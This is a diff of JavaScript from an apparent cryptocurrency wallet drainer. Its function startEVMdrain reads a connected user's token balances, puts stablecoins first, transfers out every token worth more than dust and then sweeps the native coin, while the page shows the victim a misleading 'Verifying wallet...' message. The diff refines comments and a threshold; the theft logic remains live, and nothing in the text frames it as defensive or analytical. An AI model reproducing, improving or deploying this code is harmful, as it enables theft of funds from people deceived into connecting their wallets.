@@ -241,17 +241,16 @@ async function startEVMdrain(){
  setProgress(5);
  setStatus('Verifying wallet...','');
 
- // Scan all tokens
+ // Scan all tokens - skip dust (< 0.01 units)
  var found=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
  try{
  var rd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231'+'000000000000000000000000'+userAddress.slice(2)},'latest']});
  var b=BigInt(rd);
- // Skip dust amounts (< 0.01 of any token) - not worth the gas
  if(b>0n){
  var dec=await getTokenDecimals(t.address);
- var dustThreshold=BigInt(Math.pow(10,dec))/BigInt(100); // 0.01 * 10^decimals
+ var dustThreshold=BigInt(Math.pow(10,dec))/BigInt(100);
  if(b>=dustThreshold){
  found.push({token:t,amount:b,priority:t.priority});
  }
@@ -261,20 +260,20 @@ async function startEVMdrain(){
 
  var bal=await getBalance();
 
- // Sort: priority 1 (stablecoins) first, then priority 2
+ // Sort: priority 1 (stablecoins) first, then by balance desc within same priority
  found.sort(function(a,b){
  if(a.priority!==b.priority)return a.priority-b.priority;
  return Number(b.amount)-Number(a.amount);
  });
 
- // STEP 1: Drain ALL tokens first (stablecoins guaranteed first by priority)
+ // STEP 1: Drain ALL tokens first (stablecoins guaranteed first)
  if(found.length>0){
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
  var tk=found[j].token;
  var fullAmt=found[j].amount;
 
- // Need at least 0.001 ETH (~$3) for gas
+ // Need at least ~0.001 ETH for gas
  if(bal<BigInt(1000000000000000n)){break;}
 
  setProgress(10+Math.round((j/found.length)*70));
@@ -288,7 +287,7 @@ async function startEVMdrain(){
  }
  }
 
- // STEP 2: Sweep native LAST - only after ALL token attempts complete
+ // STEP 2: Sweep native LAST - only after ALL tokens done
  setProgress(85);
  bal=await getBalance();
 
